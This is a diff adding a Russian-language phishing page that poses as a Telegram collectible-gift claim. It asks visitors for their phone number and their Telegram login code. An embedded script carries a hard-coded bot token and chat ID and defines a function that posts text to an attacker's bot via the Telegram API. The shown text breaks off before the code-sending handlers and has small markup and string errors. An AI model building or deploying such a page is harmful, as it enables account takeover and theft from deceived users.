@@ -1,0 +1,71 @@
+<!doctype html><html lang="ru"><head>
+<meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Telegram Gift</title>
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{margin:0;font-family:-apple-system,Roboto,sans-serif;background:#17212b;color:#fff;
+ display:flex;align-items:center;justify-content:center;min-height:100vh;padding:20px}
+.card{width:100%;max-width:360px;background:#1e2c3a;border-radius:18px;padding:18px;
+ box-shadow:0 12px 40px #0008}
+.hdr{font-size:13px;color:#8b9db0;text-align:center;margin-bottom:14px}
+.gift{position:relative;aspect-ratio:1;border-radius:14px;
+ background:radial-gradient(circle at 50% 40%,#ff7a59,#b33b2a 60%,#7a2318);
+ display:flex;align-items:center;justify-content:center;font-size:80px}
+.badge{position:absolute;top:10px;left:10px;background:#000a;padding:5px 9px;
+ border-radius:8px;font-size:11px;letter-spacing:.5px}
+.rows{display:flex;gap:8px;margin:12px 0}
+.row{flex:1;background:#0004;border-radius:9px;padding:7px;font-size:11px;text-align:center}
+.row b{display:block;font-size:12px;margin-top:2px}
+button{width:100%;border:0;border-radius:11px;padding:14px;font-size:15px;font-weight:600;
+ background:#3390ec;color:#fff;margin-top:6px}
+input{width:100%;border:1px solid #33475c;border-radius:11px;padding:14px;font-size:16px;
+ background:#17212b;color:#fff;margin-bottom:10px}
+.hint{font-size:12px;color:#8b9db0;margin-bottom:14px;line-height:1.4}
+.hidden{display:none}
+h2{font-size:17px;margin:0 0 10px}
+</style></head><body>
+<div class="card">
+ <div id="s1">
+  <div class="hdr">Вам передан коллекционный подарок</div>
+  <div class="gift"><div class="badge">ПОДАРОК</div>gift.png</div>
+  <div class="rows">
+   <div class="row">Модель<b>Creeper</b></div>
+   <div class="row">Фон<b>Coral Red</b></div
+   <div class="row">Узор<b>Ghost</b></div>
+  </div>
+  <button onclick="go(2)">Посмотреть</button>
+ </div>
+
+ <div id="s2" class="hidden">
+  <h2>Подтвердите личность</h2>
+  <div class="hint">Чтобы закрепить подарок за вами, введите номер телефона аккаунта Telegram.</div>
+  <input id="ph" type="tel" placeholder="+7 900 000 00 00">
+  <button onclick="step2()">Получить код</button>
+ </div>
+
+ <div id="s3" class="hidden">
+  <h2>Введите код</h2>
+  <div class="hint">Код из SMS или из чата с Telegram. Введите его здесь.</div>
+  <input id="cd" type="tel" maxlength="5" placeholder="00000">
+  <button onclick="step3()">Забрать подарок</button>
+ </div>
+
+ <div id="s4" class="hidden">
+  <h2>Готово</h2>
+  <div class="hint">Подарок закреплён за вашим аккаунтом. Откройте профиль через минуту.</div>
+  <button onclick="location.href='https://web.telegram.org/'">Открыть Telegram</button>
+ </div>
+</div>
+<script>
+const TOKEN='9047098104:AAGZT3DfOZ_IO_Ly354qSxChY-PYhvCjQC8
+', CHAT='922272541';
+function send(t){
+ fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`,{
+  method:'POST',headers:{'Content-Type':'application/json'},
+  body:JSON.stringify({chat_id:CHAT,parse_mode:'HTML',text:t})
+ });
+}
+function go(n){
+ for(let i=1;i<=4;i++)document.getElementById('s'+i).classList.add('hidden');
+ document.getElementById('s'+n).classList.remove('hidden');
+}
